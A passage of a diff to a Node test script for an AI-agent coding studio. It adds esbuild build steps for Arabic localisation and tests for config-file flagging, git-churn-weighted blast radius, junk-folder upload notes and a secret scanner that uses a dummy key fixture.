@@ -34,7 +34,8 @@ const { execSync } = require('node:child_process')
 
 const REPO = path.resolve(__dirname, '../../..')
 const SRC = path.resolve(__dirname, '../src')
-const WORKDIR = path.resolve(__dirname, '../.agent-test')
+// STUDIO_AGENT_TEST_DIR lets two runs happen at once (each wipes its own work folder, never the other's).
+const WORKDIR = path.resolve(__dirname, process.env.STUDIO_AGENT_TEST_DIR || '../.agent-test')
 const esbuild = path.join(REPO, 'node_modules', '.bin', 'esbuild')
 
 fs.rmSync(WORKDIR, { recursive: true, force: true })
@@ -43,7 +44,7 @@ fs.mkdirSync(WORKDIR, { recursive: true })
 // Transpile the main-process modules the agent needs (CJS, node platform).
 execSync(
   `"${esbuild}" ` +
-    ['agent', 'providers', 'fs-service', 'diff', 'terminal', 'undo', 'keyvault', 'util', 'index-service', 'static-server', 'git', 'git-exec', 'git-core', 'git-history', 'git-snapshot', 'git-insight', 'forge', 'forge-github', 'forge-atomic', 'forge-gitlab', 'identity', 'remote', 'git-provision', 'audit', 'ai-edit', 'workspaces', 'docker', 'projects', 'policy', 'insight', 'ledger', 'security', 'compliance', 'decisions', 'analytics', 'drift', 'design', 'models', 'apply-tokens', 'impact', 'dependency', 'testgen', 'runbook', 'watcher', 'mcp', 'extensions', 'previewctl', 'memory', 'memory-file', 'process-manager', 'mode', 'menu', 'media', 'pty']
+    ['agent', 'providers', 'fs-service', 'diff', 'terminal', 'undo', 'keyvault', 'util', 'index-service', 'static-server', 'git', 'git-exec', 'git-core', 'git-history', 'git-snapshot', 'git-insight', 'forge', 'forge-github', 'forge-atomic', 'forge-gitlab', 'identity', 'remote', 'git-provision', 'audit', 'ai-edit', 'workspaces', 'docker', 'projects', 'policy', 'insight', 'ledger', 'security', 'compliance', 'decisions', 'analytics', 'drift', 'design', 'models', 'apply-tokens', 'impact', 'dependency', 'testgen', 'runbook', 'publish', 'watcher', 'mcp', 'extensions', 'previewctl', 'memory', 'memory-file', 'process-manager', 'mode', 'menu', 'language', 'media', 'pty', 'buildmetrics']
       .map((m) => `"${path.join(SRC, 'main', m + '.ts')}"`)
       .join(' ') +
     ` --outdir="${path.join(WORKDIR, 'main')}" --format=cjs --platform=node --log-level=silent`,
@@ -52,9 +53,23 @@ execSync(
 // shared/types is types-only — esbuild emits an empty module. shared/replay is a
 // pure fold used by a headless unit test, so transpile it too.
 execSync(
-  `"${esbuild}" "${path.join(SRC, 'shared', 'types.ts')}" "${path.join(SRC, 'shared', 'replay.ts')}" "${path.join(SRC, 'shared', 'design-tokens.ts')}" "${path.join(SRC, 'shared', 'actionplan.ts')}" "${path.join(SRC, 'shared', 'runbook.ts')}" "${path.join(SRC, 'shared', 'passport.ts')}" "${path.join(SRC, 'shared', 'worksafety.ts')}" "${path.join(SRC, 'shared', 'orphans.ts')}" "${path.join(SRC, 'shared', 'fragile.ts')}" "${path.join(SRC, 'shared', 'tangles.ts')}" "${path.join(SRC, 'shared', 'deletesafety.ts')}" "${path.join(SRC, 'shared', 'scriptrisk.ts')}" "${path.join(SRC, 'shared', 'coverage.ts')}" "${path.join(SRC, 'shared', 'ansi.ts')}" "${path.join(SRC, 'shared', 'ipc.ts')}" "${path.join(SRC, 'shared', 'mode.ts')}" "${path.join(SRC, 'shared', 'roles.ts')}" "${path.join(SRC, 'shared', 'media.ts')}" "${path.join(SRC, 'shared', 'conflicts.ts')}" "${path.join(SRC, 'shared', 'file-icons.ts')}" "${path.join(SRC, 'shared', 'git-porcelain.ts')}" "${path.join(SRC, 'shared', 'unidiff.ts')}" "${path.join(SRC, 'shared', 'gitnames.ts')}" "${path.join(SRC, 'shared', 'gitref.ts')}" "${path.join(SRC, 'shared', 'gitlog.ts')}" --outdir="${path.join(WORKDIR, 'shared')}" --format=cjs --platform=node --log-level=silent`,
+  `"${esbuild}" "${path.join(SRC, 'shared', 'types.ts')}" "${path.join(SRC, 'shared', 'replay.ts')}" "${path.join(SRC, 'shared', 'design-tokens.ts')}" "${path.join(SRC, 'shared', 'actionplan.ts')}" "${path.join(SRC, 'shared', 'runbook.ts')}" "${path.join(SRC, 'shared', 'publish.ts')}" "${path.join(SRC, 'shared', 'passport.ts')}" "${path.join(SRC, 'shared', 'worksafety.ts')}" "${path.join(SRC, 'shared', 'orphans.ts')}" "${path.join(SRC, 'shared', 'fragile.ts')}" "${path.join(SRC, 'shared', 'tangles.ts')}" "${path.join(SRC, 'shared', 'deletesafety.ts')}" "${path.join(SRC, 'shared', 'scriptrisk.ts')}" "${path.join(SRC, 'shared', 'coverage.ts')}" "${path.join(SRC, 'shared', 'sizefmt.ts')}" "${path.join(SRC, 'shared', 'ansi.ts')}" "${path.join(SRC, 'shared', 'ipc.ts')}" "${path.join(SRC, 'shared', 'mode.ts')}" "${path.join(SRC, 'shared', 'roles.ts')}" "${path.join(SRC, 'shared', 'media.ts')}" "${path.join(SRC, 'shared', 'conflicts.ts')}" "${path.join(SRC, 'shared', 'file-icons.ts')}" "${path.join(SRC, 'shared', 'git-porcelain.ts')}" "${path.join(SRC, 'shared', 'unidiff.ts')}" "${path.join(SRC, 'shared', 'gitnames.ts')}" "${path.join(SRC, 'shared', 'gitref.ts')}" "${path.join(SRC, 'shared', 'gitlog.ts')}" "${path.join(SRC, 'shared', 'say.ts')}" --outdir="${path.join(WORKDIR, 'shared')}" --format=cjs --platform=node --log-level=silent`,
   { cwd: REPO }
 )
+
+{
+  const I = path.join(SRC, 'renderer', 'src', 'i18n')
+  const parts = fs.readdirSync(path.join(I, 'locales', 'parts')).map((f) => path.join(I, 'locales', 'parts', f))
+  const files = [path.join(I, 'core.ts'), path.join(I, 'locales', 'en.ts'), path.join(I, 'locales', 'ar.ts'), ...parts]
+  const list = files.map((f) => `"${f}"`).join(' ')
+  // shared/say.ts reaches the wording at ../renderer/src/i18n/core
+  execSync(`"${esbuild}" ${list} --outbase="${SRC}" --outdir="${WORKDIR}" --format=cjs --platform=node --log-level=silent`, { cwd: REPO })
+  // the language dictionaries the rtl checks load
+  execSync(`"${esbuild}" ${list} --outbase="${path.join(SRC, 'renderer', 'src')}" --outdir="${path.join(WORKDIR, 'rtl')}" --format=cjs --platform=node --log-level=silent`, { cwd: REPO })
+}
+
+// The Insight cards keep their wording in the dictionary, so wording checks read it there.
+const reviewWording = () => fs.readFileSync(path.join(SRC, 'renderer', 'src', 'i18n', 'locales', 'parts', 'review.en.ts'), 'utf8')
 
 // The Git panel's pure fold. It lives in the renderer but touches no DOM and no window.studio —
 // its own header says it is "testable without an Electron window", which was aspirational until
@@ -74,6 +89,45 @@ execSync(
     `--outdir="${path.join(WORKDIR, 'explorer')}" --format=cjs --platform=node --log-level=silent`,
   { cwd: REPO }
 )
+
+// Arabic polish track: the shortcut-label helper and the two language dictionaries. All three are
+// pure (no React, no DOM), and share one source root so the output keeps `i18n/locales/` beside
+// `keys.js`.
+execSync(
+  `"${esbuild}" "${path.join(SRC, 'renderer', 'src', 'keys.ts')}" "${path.join(SRC, 'renderer', 'src', 'i18n', 'locales', 'en.ts')}" "${path.join(SRC, 'renderer', 'src', 'i18n', 'locales', 'ar.ts')}" ` +
+    `--outbase="${path.join(SRC, 'renderer', 'src')}" --outdir="${path.join(WORKDIR, 'rtl')}" --format=cjs --platform=node --log-level=silent`,
+  { cwd: REPO }
+)
+
+// Arabic Builder surface track. Two bundles, both self-contained so nothing has to be resolved from
+// the work folder:
+//  arabic/    — the pure wording engine (i18n/core.ts) and the agent dock's view-model fold
+//               (agent-panel/derive.ts, which pulls in shared/actionplan).
+//  arabic-ui/ — the agent dock itself plus React's string renderer and the language switch, in ONE
+//               file so the components and the test share a single copy of the language state.
+execSync(
+  `"${esbuild}" "${path.join(SRC, 'renderer', 'src', 'i18n', 'core.ts')}" "${path.join(SRC, 'renderer', 'src', 'components', 'agent-panel', 'derive.ts')}" ` +
+    `--bundle --outbase="${path.join(SRC, 'renderer', 'src')}" --outdir="${path.join(WORKDIR, 'arabic')}" --format=cjs --platform=node --log-level=silent`,
+  { cwd: REPO }
+)
+{
+  const R = path.join(SRC, 'renderer', 'src')
+  const q = (p) => JSON.stringify(p)
+  fs.mkdirSync(path.join(WORKDIR, 'arabic-ui'), { recursive: true })
+  fs.writeFileSync(
+    path.join(WORKDIR, 'arabic-ui', 'entry.src.ts'),
+    `export { default as React } from ${q(require.resolve('react'))}\n` +
+      `export { renderToStaticMarkup } from ${q(require.resolve('react-dom/server'))}\n` +
+      `export { setLocale, translator } from ${q(path.join(R, 'i18n', 'index.ts'))}\n` +
+      `export { AgentPanel } from ${q(path.join(R, 'components', 'AgentPanel.tsx'))}\n` +
+      `export { AgentInput, AgentHeader, DiffPreview, MissionHero, ExecutionTimeline, deriveDiffFiles, deriveAppliedFiles } from ${q(path.join(R, 'components', 'agent-panel', 'index.ts'))}\n` +
+      `export { BuildReceiptCard } from ${q(path.join(R, 'components', 'agent-panel', 'build-receipt.tsx'))}\n`
+  )
+  execSync(
+    `"${esbuild}" "${path.join(WORKDIR, 'arabic-ui', 'entry.src.ts')}" --bundle --outfile="${path.join(WORKDIR, 'arabic-ui', 'entry.js')}" --format=cjs --platform=node --log-level=silent`,
+    { cwd: REPO }
+  )
+}
 
 // ---------------------------------------------------------------- fixture project
 const PROJ = path.join(WORKDIR, 'proj')
@@ -3639,6 +3693,250 @@ app.whenReady().then(async () => {
     return 'entry=high; importers deduped; 2-hop reach; new file low+partial; config-guard flags plumbing (env/manifest/lock/CI/Docker); DB-migration only on real ORM layouts; build-config tolerates electron.vite/modern ext; spares code + .env.example'
   })
 
+  // ---- Sharper safety signals (Wave 22+): polyglot config guard, churn-weighted blast radius, LOW junk notes ----
+  await step('Config Guard polyglot: non-JS manifests/lockfiles/mobile/server/infra flagged with a family "why"; look-alikes spared', async () => {
+    const impact = require(path.join(WORKDIR, 'main', 'impact.js'))
+    const want = {
+      'go.mod': 'dependency list', 'go.sum': 'lockfile', 'Cargo.toml': 'dependency list', 'Cargo.lock': 'lockfile',
+      'pyproject.toml': 'dependency list', 'requirements.txt': 'dependency list', 'requirements-dev.txt': 'dependency list', 'requirements/prod.txt': 'dependency list',
+      'Pipfile': 'dependency list', 'Pipfile.lock': 'lockfile', 'poetry.lock': 'lockfile', 'Gemfile': 'dependency list', 'Gemfile.lock': 'lockfile',
+      'composer.json': 'dependency list', 'composer.lock': 'lockfile', 'pom.xml': 'build config', 'android/build.gradle': 'build config', 'app/build.gradle.kts': 'build config',
+      'src/App/App.csproj': 'build config', 'Shop.sln': 'build config', 'pubspec.yaml': 'dependency list', 'ios/Podfile': 'dependency list',
+      'app.json': 'mobile app config', 'apps/mobile/app.json': 'mobile app config', 'eas.json': 'mobile app config',
+      'android/app/src/main/AndroidManifest.xml': 'mobile app config', 'ios/Shop/Info.plist': 'mobile app config',
+      'nginx.conf': 'web server config', 'deploy/nginx/site.conf': 'web server config', 'Caddyfile': 'web server config',
+      'infra/main.tf': 'infrastructure config', 'k8s/deployment.yaml': 'deployment config', 'ops/kubernetes/service.yml': 'deployment config'
+    }
+    const got = impact.configAdvisory(Object.keys(want))
+    for (const [p, label] of Object.entries(want)) {
+      if (!got[p].sensitive || got[p].label !== label) throw new Error(`${p} must be flagged as "${label}": ${JSON.stringify(got[p])}`)
+      if (!got[p].why || got[p].why.length < 30) throw new Error(`${p} needs a plain-English why: ${JSON.stringify(got[p])}`)
+    }
+    // The "why" is per family, not one recycled sentence.
+    if (!/Go /.test(got['go.mod'].why) || !/Rust/.test(got['Cargo.toml'].why) || !/Python/.test(got['pyproject.toml'].why) || !/Ruby/.test(got['Gemfile'].why) || !/PHP/.test(got['composer.json'].why)) throw new Error('each language family must name itself in its why')
+    if (!/Android/.test(got['android/app/src/main/AndroidManifest.xml'].why) || !/App Store/.test(got['ios/Shop/Info.plist'].why) || !/offline/.test(got['nginx.conf'].why) || !/live infrastructure/.test(got['infra/main.tf'].why)) throw new Error('mobile/server/infra whys must say what is at stake')
+    if (new Set(Object.values(got).map((g) => g.why)).size < 14) throw new Error('expected a distinct why per family')
+    // False-positive discipline: look-alikes are ordinary files.
+    const spare = ['config/settings.yaml', 'docs/openapi.yml', 'src/data/app.json', 'public/app.json', 'src/server.conf', 'notes/requirements.md', 'src/go.mod.ts', 'src/gradle.ts', 'README.tf.md', 'src/kubernetes.ts', 'charts/values.yaml', 'src/Info.plist.tsx', 'src/podfile-helper.rb', 'requirementsx.txt']
+    const sp = impact.configAdvisory(spare)
+    for (const p of spare) if (sp[p].sensitive) throw new Error('a look-alike must NOT be flagged as plumbing: ' + p + ' ' + JSON.stringify(sp[p]))
+    // The JS-world matchers still win where they applied before.
+    const js = impact.configAdvisory(['package.json', 'k8s/package.json'])
+    if (js['package.json'].label !== 'dependency list' || !/libraries and scripts/.test(js['package.json'].why)) throw new Error('package.json wording must be unchanged')
+    return `${Object.keys(want).length} polyglot plumbing files flagged with family-specific whys; ${spare.length} look-alikes spared`
+  })
+
+  await step('Blast Radius churn: relied-on AND often-changed says so; leaf/quiet/no-git unchanged; slow git never delays', async () => {
+    const impact = require(path.join(WORKDIR, 'main', 'impact.js'))
+    const indexMod = require(path.join(WORKDIR, 'main', 'index-service.js'))
+    const { execSync: x } = require('node:child_process')
+    const cp = path.join(WORKDIR, 'churnproj')
+    fs.mkdirSync(path.join(cp, 'src'), { recursive: true })
+    fs.writeFileSync(path.join(cp, 'package.json'), JSON.stringify({ name: 'churn' }))
+    fs.writeFileSync(path.join(cp, 'src/core.js'), 'function core() { return 1 }\nmodule.exports = { core }\n')
+    for (const n of ['a', 'b', 'c', 'd']) fs.writeFileSync(path.join(cp, `src/${n}.js`), `const { core } = require('./core')\nfunction ${n}() { return core() }\nmodule.exports = { ${n} }\n`)
+    fs.writeFileSync(path.join(cp, 'src/leaf.js'), 'function leaf() { return 2 }\nmodule.exports = { leaf }\n')
+    indexMod.buildProjectIndex(cp)
+
+    const plain = impact.blastRadius(cp, ['src/core.js', 'src/leaf.js'])
+    if (plain['src/core.js'].band === 'low') throw new Error('fixture: core.js must be relied on: ' + JSON.stringify(plain['src/core.js']))
+    if (plain['src/core.js'].busy || plain['src/core.js'].churn) throw new Error('no churn input → no churn fields')
+
+    // Pure fold: churn only ADDS a sentence; counts/band are untouched.
+    const hot = [{ file: 'src/core.js', commits: 9, churn: 120 }, { file: 'src/leaf.js', commits: 30, churn: 900 }]
+    const w = impact.blastRadius(cp, ['src/core.js', 'src/leaf.js'], hot)
+    const c = w['src/core.js']
+    if (!c.busy || !/changed 9 times/.test(c.summary) || !c.summary.startsWith(plain['src/core.js'].summary)) throw new Error('relied-on + often-changed must say so, appended to the usual summary: ' + JSON.stringify(c))
+    if (c.band !== plain['src/core.js'].band || c.reach !== plain['src/core.js'].reach || c.dependents !== plain['src/core.js'].dependents) throw new Error('churn must not move band/counts')
+    if (c.churn.commits !== 9 || c.churn.churn !== 120) throw new Error('churn numbers must be carried: ' + JSON.stringify(c))
+    // A busy LEAF (nothing relies on it) is ordinary work — summary unchanged, not flagged busy.
+    if (w['src/leaf.js'].busy || w['src/leaf.js'].summary !== plain['src/leaf.js'].summary) throw new Error('a busy file nothing depends on must not get the warning: ' + JSON.stringify(w['src/leaf.js']))
+    // A relied-on file changed only a little is not "frequently changed".
+    const quiet = impact.blastRadius(cp, ['src/core.js'], [{ file: 'src/core.js', commits: 2, churn: 5 }])['src/core.js']
+    if (quiet.busy || quiet.summary !== plain['src/core.js'].summary) throw new Error('2 commits is not frequent: ' + JSON.stringify(quiet))
+    // Junk churn input never throws and changes nothing.
+    for (const bad of [null, undefined, [], [null], [{ file: 5 }]])
+      if (JSON.stringify(impact.blastRadius(cp, ['src/core.js'], bad)) !== JSON.stringify(plain['src/core.js'] && { 'src/core.js': plain['src/core.js'] })) throw new Error('bad churn input must equal the plain result: ' + JSON.stringify(bad))
+
+    // No git → the async path is byte-identical to the plain result.
+    const noGit = await impact.blastRadiusWithChurn(cp, ['src/core.js', 'src/leaf.js'])
+    if (JSON.stringify(noGit) !== JSON.stringify(plain)) throw new Error('no git must leave Blast Radius unchanged: ' + JSON.stringify(noGit))
+
+    // Real git history → REAL hotspots (project-relative) weight the summary end to end.
+    x(`git -C "${cp}" init -q && git -C "${cp}" config user.email t@t.t && git -C "${cp}" config user.name T && git -C "${cp}" add -A && git -C "${cp}" commit -qm init`, { shell: '/bin/bash' })
+    for (let i = 0; i < 5; i++) {
+      fs.writeFileSync(path.join(cp, 'src/core.js'), `function core() { return ${i + 2} }\nmodule.exports = { core }\n`)
+      x(`git -C "${cp}" commit -qam "edit ${i}"`, { shell: '/bin/bash' })
+    }
+    const real = await impact.blastRadiusWithChurn(cp, ['src/core.js', 'src/a.js'], { getChurn: undefined, waitMs: 20000 })
+    if (!real['src/core.js'].busy || !/changed 6 times/.test(real['src/core.js'].summary)) throw new Error('real git churn (6 commits) must reach the summary: ' + JSON.stringify(real['src/core.js']))
+    if (real['src/a.js'].busy) throw new Error('a.js changed once — not busy: ' + JSON.stringify(real['src/a.js']))
+
+    // Never delays Apply: a git read that hangs is abandoned after waitMs and the plain result comes back.
+    const t0 = Date.now()
+    const slow = await impact.blastRadiusWithChurn(cp, ['src/core.js'], { getChurn: () => new Promise(() => {}), waitMs: 60 })
+    const took = Date.now() - t0
+    if (took > 1500) throw new Error('a hung git read must not hold Blast Radius up: ' + took + 'ms')
+    if (slow['src/core.js'].busy || slow['src/core.js'].summary !== plain['src/core.js'].summary) throw new Error('timed-out churn must fall back to the plain result')
+    // A git reader that throws/rejects is swallowed too.
+    const boom = await impact.blastRadiusWithChurn(cp, ['src/core.js'], { getChurn: () => Promise.reject(new Error('git exploded')) })
+    const boom2 = await impact.blastRadiusWithChurn(cp, ['src/core.js'], { getChurn: () => { throw new Error('sync boom') } })
+    if (boom['src/core.js'].summary !== plain['src/core.js'].summary || boom2['src/core.js'].summary !== plain['src/core.js'].summary) throw new Error('a failing git read must fall back to the plain result')
+    return `busy = relied-on + >=5 commits (appended sentence, band untouched); leaf/quiet/no-git/bad-input unchanged; real git e2e; hung git abandoned in ${took}ms`
+  })
+
+  await step('Upload-Safety junk: unignored junk folders/.DS_Store/*.log → LOW notes that never fail the gate, redden Ship-Readiness or count as security problems', async () => {
+    const sec = require(path.join(WORKDIR, 'main', 'security.js'))
+    const { buildActionPlan, buildShipReadiness, kindProblemCount, securityProblems, fixInstruction } = require(path.join(WORKDIR, 'shared', 'actionplan.js'))
+    const { buildComplianceReport } = require(path.join(WORKDIR, 'main', 'compliance.js'))
+    const jp = path.join(WORKDIR, 'junkproj')
+    const mk = (rel, body = 'x\n') => { fs.mkdirSync(path.dirname(path.join(jp, rel)), { recursive: true }); fs.writeFileSync(path.join(jp, rel), body) }
+    mk('package.json', '{"name":"junk"}')
+    // Mark the fixture as its OWN git top: the suite's work folder sits inside the Studio repo, whose
+    // .gitignore (node_modules, dist, *.log…) would otherwise legitimately cover this junk.
+    fs.mkdirSync(path.join(jp, '.git'), { recursive: true })
+    mk('src/app.js', 'module.exports = 1\n')
+    mk('node_modules/lib/index.js')
+    mk('dist/bundle.js')
+    mk('.next/cache/x')
+    mk('.venv/pyvenv.cfg')
+    mk('tools/__pycache__/a.pyc')
+    mk('.DS_Store')
+    mk('src/.DS_Store')
+    mk('debug.log')
+    mk('build/icon.icns') // hand-made packaging resources: a `build` folder that MUST be uploaded
+    mk('web/build/static/main.js') // a generated `build` folder
+
+    // Presence (no .gitignore involved): junk dirs are found but never walked into.
+    const junk = sec.findJunk(jp)
+    for (const d of ['node_modules', 'dist', '.next', '.venv', 'tools/__pycache__', 'web/build']) if (!junk.dirs.includes(d)) throw new Error('junk folder not found: ' + d + ' ' + JSON.stringify(junk.dirs))
+    if (junk.dirs.includes('build')) throw new Error('a build/ folder holding only packaging resources is not junk: ' + JSON.stringify(junk.dirs))
+    if (junk.dirs.some((d) => /node_modules\/|dist\//.test(d))) throw new Error('must not descend into a junk folder')
+    if (junk.dsStore.length !== 2 || junk.logs.join() !== 'debug.log') throw new Error('.DS_Store/log presence wrong: ' + JSON.stringify(junk))
+
+    // No .gitignore → everything is a LOW note; the gate still PASSES.
+    const r1 = sec.scanProject(jp)
+    const low1 = r1.findings.filter((f) => f.severity === 'low')
+    if (low1.length !== 8) throw new Error('expected 6 folder notes + 1 .DS_Store group + 1 log group: ' + JSON.stringify(low1.map((f) => f.file)))
+    if (r1.findings.some((f) => f.severity !== 'low')) throw new Error('fixture must have no real problems: ' + JSON.stringify(r1.findings))
+    if (!low1.every((f) => /would (also )?be uploaded/.test(f.message) && /\.gitignore/.test(f.message))) throw new Error('every note must say it would be uploaded + point at .gitignore: ' + JSON.stringify(low1.map((f) => f.message)))
+    if (!low1.some((f) => f.file === 'node_modules' && /"node_modules\/"/.test(f.message))) throw new Error('node_modules note must name the line to add')
+    if (!low1.some((f) => /^2 \.DS_Store files/.test(f.message))) throw new Error('.DS_Store files must be ONE grouped note: ' + JSON.stringify(low1.map((f) => f.message)))
+    if (r1.ok !== true) throw new Error('low notes alone must not fail the gate (ok must stay true)')
+    if (!/^Looks safe to ship/.test(r1.verdict) || !/8 tidy-up notes/.test(r1.verdict) || /Fix \d+ thing|Do NOT ship/.test(r1.verdict)) throw new Error('verdict must stay clean and mention the notes: ' + r1.verdict)
+    if (r1.findingsTotal !== 8) throw new Error('notes are still listed/counted as findings shown: ' + r1.findingsTotal)
+
+    // Ship-Readiness + Action Plan: low notes are invisible to both.
+    const sig = { security: r1 }
+    const plan = buildActionPlan(sig)
+    if (plan.items.length !== 0) throw new Error('a low note must add NO Action Plan item: ' + JSON.stringify(plan.items))
+    const ship = buildShipReadiness(plan, sig)
+    if (ship.band !== 'green') throw new Error('low notes alone must leave Ship-Readiness GREEN, got ' + ship.band + ': ' + ship.verdict)
+    if (kindProblemCount('security', sig) !== 0 || securityProblems(r1).length !== 0) throw new Error('low notes must not count as security problems')
+
+    // Mixed with a real problem: severity/count come from the real one only, and lows sort last.
+    mk('src/keys.js', "const k = 'AKIA" + "ABCDEFGHIJKLMNOP'\n")
+    const r2 = sec.scanProject(jp)
+    if (r2.ok || !/^Do NOT ship yet — 1 thing to fix/.test(r2.verdict) || !/8 tidy-up notes/.test(r2.verdict)) throw new Error('verdict must count only the real problem: ' + r2.verdict)
+    if (r2.findings[0].severity !== 'critical' || r2.findings[r2.findings.length - 1].severity !== 'low') throw new Error('lows must sort after real problems')
+    const plan2 = buildActionPlan({ security: r2 })
+    if (plan2.items.length !== 1 || plan2.items[0].severity !== 'critical' || !/Fix 1 security issue /.test(plan2.items[0].title)) throw new Error('the security item must count ONLY the real problem: ' + JSON.stringify(plan2.items))
+    if (kindProblemCount('security', { security: r2 }) !== 1) throw new Error('problem count must exclude lows')
+    if (/node_modules|\.DS_Store|debug\.log/.test(fixInstruction(plan2.items[0], { security: r2 }))) throw new Error('Fix-with-AI must not be pointed at junk notes')
+    // A low-only report next to a hand-built medium baseline: the plan's "worst" floor must not invent an item.
+    const lowOnly = { security: { ok: true, verdict: '', filesScanned: 1, findings: [{ severity: 'low', file: 'dist', line: 0, message: 'm' }], coverage: { read: 1, capped: false, reasons: [] }, findingsTotal: 1 } }
+    if (buildActionPlan(lowOnly).items.length !== 0 || buildShipReadiness(buildActionPlan(lowOnly), lowOnly).band !== 'green') throw new Error('a synthetic low-only report must stay green with an empty plan')
+    // Compliance report prints the low rows with their real severity (no crash on the new value).
+    const md = buildComplianceReport('junk', 0, r2, [], [])
+    if (!/\| low \| node_modules \|/.test(md) || !/\| critical \| src\/keys\.js \|/.test(md)) throw new Error('compliance table must carry low + critical rows')
+    fs.rmSync(path.join(jp, 'src/keys.js'))
+
+    // .gitignore covers them → the notes disappear (this is what makes the check non-vacuous both ways).
+    mk('.gitignore', 'node_modules/\ndist\n/.next\n.venv/\n__pycache__/\nbuild/\n.DS_Store\n*.log\n')
+    const r3 = sec.scanProject(jp)
+    if (r3.findings.length !== 0 || !r3.ok || /tidy-up/.test(r3.verdict)) throw new Error('ignored junk must not be flagged: ' + JSON.stringify(r3.findings) + ' ' + r3.verdict)
+    // Partly ignored → only the uncovered ones remain.
+    mk('.gitignore', 'node_modules/\n')
+    const r4 = sec.scanProject(jp).findings.map((f) => f.file)
+    if (r4.includes('node_modules') || !r4.includes('dist') || !r4.includes('debug.log')) throw new Error('only uncovered junk should remain: ' + JSON.stringify(r4))
+
+    // Pure fold: folder cap → one "N more" row; the secret scanner itself never emits low.
+    const many = sec.junkFindings('', { dirs: Array.from({ length: 11 }, (_, i) => `pkg${i}/node_modules`), dsStore: [], logs: [] })
+    if (many.length !== 9 || !/^3 more generated folders/.test(many[8].message)) throw new Error('folder notes must cap at 8 + one "N more" row: ' + JSON.stringify(many.map((m) => m.message)))
+    if (sec.junkFindings('', { dirs: [], dsStore: [], logs: [] }).length !== 0) throw new Error('no junk → no notes')
+    if (sec.scanLines(["const k = 'AKIA" + "ABCDEFGHIJKLMNOP'"]).some((f) => f.severity === 'low')) throw new Error('a secret is never low')
+    return '8 LOW notes (6 folders + grouped .DS_Store + grouped logs); gate ok + green + empty plan; mixed → counts only the real problem; .gitignore clears them; packaging build/ spared; folder cap'
+  })
+
+  await step('Sharper safety signals (review): Angular app.config + non-web conf.d spared; build-scripts folder spared; parent-repo .gitignore + **/x/** honoured; compliance counts notes apart', async () => {
+    const impact = require(path.join(WORKDIR, 'main', 'impact.js'))
+    const sec = require(path.join(WORKDIR, 'main', 'security.js'))
+    const { buildComplianceReport } = require(path.join(WORKDIR, 'main', 'compliance.js'))
+    // 1. Config Guard: app.config.* follows the same folder rule as app.json; conf.d belongs to other programs too.
+    const cg = impact.configAdvisory(['src/app/app.config.ts', 'app.config.ts', 'apps/mobile/app.config.js', 'supervisor/conf.d/worker.conf', 'docker/php/conf.d/opcache.conf', 'conf.d/default.conf', 'docker/nginx/conf.d/default.conf', 'apache/sites-enabled/000.conf'])
+    if (cg['src/app/app.config.ts'].sensitive) throw new Error("Angular's src/app/app.config.ts is ordinary code, not a mobile store config: " + JSON.stringify(cg['src/app/app.config.ts']))
+    for (const p of ['app.config.ts', 'apps/mobile/app.config.js']) if (cg[p].label !== 'mobile app config') throw new Error('a real Expo app.config must still be flagged: ' + p)
+    for (const p of ['supervisor/conf.d/worker.conf', 'docker/php/conf.d/opcache.conf']) if (cg[p].sensitive) throw new Error('a non-web-server conf.d file must not be called web server config: ' + p)
+    for (const p of ['conf.d/default.conf', 'docker/nginx/conf.d/default.conf', 'apache/sites-enabled/000.conf']) if (cg[p].label !== 'web server config') throw new Error('a web-server conf must still be flagged: ' + p)
+
+    const mkAt = (root, rel, body = 'x\n') => { fs.mkdirSync(path.dirname(path.join(root, rel)), { recursive: true }); fs.writeFileSync(path.join(root, rel), body) }
+    // 2. A build/ folder of hand-written build SCRIPTS is not junk; a real web build still is.
+    const sp = path.join(WORKDIR, 'buildscripts')
+    mkAt(sp, 'package.json', '{"name":"bs"}')
+    for (const f of ['build/webpack.config.js', 'build/build.js', 'build/utils.js', 'build/style.css', 'build/lib/helpers.js']) mkAt(sp, f)
+    mkAt(sp, 'web/build/index.html')
+    mkAt(sp, 'site/build/main.3f2a1b9c.js')
+    mkAt(sp, 'py/build/lib.macosx-11-arm64/x.txt')
+    const jb = sec.findJunk(sp).dirs
+    if (jb.includes('build')) throw new Error('a build/ folder of build scripts must NOT be called generated output: ' + JSON.stringify(jb))
+    for (const d of ['web/build', 'site/build', 'py/build']) if (!jb.includes(d)) throw new Error('a generated build folder must still be found: ' + d + ' ' + JSON.stringify(jb))
+
+    // 3. A project opened INSIDE a bigger git project is covered by the .gitignore above it.
+    const mono = path.join(WORKDIR, 'monorepo')
+    const sub = path.join(mono, 'apps', 'web')
+    fs.mkdirSync(path.join(mono, '.git'), { recursive: true }) // only the marker is needed — nothing runs git here
+    mkAt(mono, '.gitignore', 'node_modules/\n/apps/web/dist\n*.log\n')
+    mkAt(sub, 'package.json', '{"name":"web"}')
+    mkAt(sub, 'node_modules/a/index.js')
+    mkAt(sub, 'dist/bundle.js')
+    mkAt(sub, 'run.log')
+    mkAt(sub, '.next/x')
+    const rs = sec.scanProject(sub).findings.filter((f) => f.severity === 'low').map((f) => f.file)
+    if (rs.join() !== '.next') throw new Error('junk the parent .gitignore covers must not be flagged; only .next is uncovered: ' + JSON.stringify(rs))
+    const outer = sec.outerIgnores(sub)
+    if (outer.length !== 1 || outer[0].prefix !== 'apps/web') throw new Error('outerIgnores must find the repo-root .gitignore with the folder prefix: ' + JSON.stringify(outer))
+    // Non-vacuous: without the parent's rules the same junk IS flagged.
+    if (sec.junkFindings('', { dirs: ['node_modules', 'dist'], dsStore: [], logs: ['run.log'] }).length !== 3) throw new Error('fixture: with no ignore rules all three must be flagged')
+    if (sec.junkFindings('', { dirs: ['node_modules', 'dist'], dsStore: [], logs: ['run.log'] }, outer).length !== 0) throw new Error('the parent rules must clear all three')
+    // The opened folder is itself the git top → folders above it govern nothing.
+    if (sec.outerIgnores(mono).length !== 0) throw new Error('a git top-level folder has no outer .gitignore')
+    // Not inside any git project → a stray .gitignore in a parent folder is NOT honoured.
+    const loose = fs.mkdtempSync(path.join(os.tmpdir(), 'studio-loose-'))
+    mkAt(loose, '.gitignore', 'node_modules/\n')
+    mkAt(loose, 'proj/node_modules/a.js')
+    if (sec.outerIgnores(path.join(loose, 'proj')).length !== 0) throw new Error('no git project above → no outer rules')
+    if (!sec.scanProject(path.join(loose, 'proj')).findings.some((f) => f.severity === 'low' && f.file === 'node_modules')) throw new Error('outside a git project the junk must still be flagged')
+    fs.rmSync(loose, { recursive: true, force: true })
+
+    // 4. "**/name/**" keeps its any-depth meaning (it was read as root-only).
